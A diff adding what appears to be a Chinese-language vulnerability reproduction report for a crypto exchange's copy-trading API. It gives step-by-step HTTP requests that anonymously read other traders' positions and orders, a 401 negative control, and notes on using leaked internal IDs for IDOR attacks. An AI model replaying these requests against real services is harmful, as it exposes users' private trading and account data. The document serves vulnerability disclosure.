@@ -1,0 +1,52 @@
+### Step1 — 匿名取 traderUid 集合
+POST /copy-trade/square/traders/page HTTP/1.1
+Host: <HOST>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36
+Content-Type: application/json
+Origin: https://<HOST>
+Referer: https://<HOST>/zh-hk/copytrading/home
+
+{"businessType":"FUTURE","sortBy":1,"periodDays":30,"pageNo":1,"pageSize":20,"nicknameKeyword":"","hideFull":false,"winRateGte50":false,"leadingDaysGte30":false}
+
+→ HTTP 200，data.rows[].traderUid（示例结构：97392432）
+
+### Step2 — 匿名读任意交易员实时持仓（核心）
+POST /copy-trade/trader/positions/page HTTP/1.1
+Host: <HOST>
+User-Agent: <Chrome/124 UA>
+Content-Type: application/json
+Origin: https://<HOST>
+Referer: https://<HOST>/zh-hk/copytrading/home/<UID>?type=FUTURE
+
+{"traderUid":"<UID>","businessType":"FUTURE","pageNo":1,"pageSize":10}
+
+→ HTTP 200 {"code":"0","data":{"total":1,"rows":[{
+     "accountId":"<内部账户ID>","exchangeId":888,"positionId":"<内部持仓ID>",
+     "symbolId":"BTCUSDT_PERP","leverage":"100",
+     "avgPrice":"...","margin":"..."}]}}
+
+### Step3 — 匿名读任意交易员历史订单
+POST /copy-trade/trader/orders/page HTTP/1.1
+Content-Type: application/json
+
+{"traderUid":"<UID>","businessType":"FUTURE","isHistory":true,"pageNo":1,"pageSize":10}
+
+→ HTTP 200 {"orderId":<内部订单ID>,"clientOrderId":"<客户端订单号>",
+            "symbolId":"BTCUSDT_PERP","executedQty":"50","executedAmount":"..."}
+
+### Step4 — 同族白名单路由（一并验证）
+POST /copy-trade/trader/detail            {"traderUid":"<UID>","businessType":"FUTURE"}
+POST /copy-trade/trader/performance/overview {"traderUid":"<UID>","businessType":"FUTURE","periodDays":30}
+POST /copy-trade/trader/limits            {"traderUid":"<UID>","businessType":"FUTURE"}
+
+### 阴性对照（必做）
+POST /copy-trade/trader/followers/page
+{"businessType":"FUTURE","pageNo":1,"pageSize":10,"traderUid":"<UID>"}
+→ HTTP 401 {"msg":"Authentication failed. Please log in again.","code":400}
+
+对照同族 /profit-share、/stop、/userInfo 亦应为 401。
+
+### 判据汇总
+匿名 200 + 他人 traderUid 的业务数据        => 未授权访问
+同族鉴权接口 401                            => 白名单放行（不是整站无鉴权）
+rows[].accountId / positionId / orderId     => 内部对象 ID 种子，可转 IDOR 面
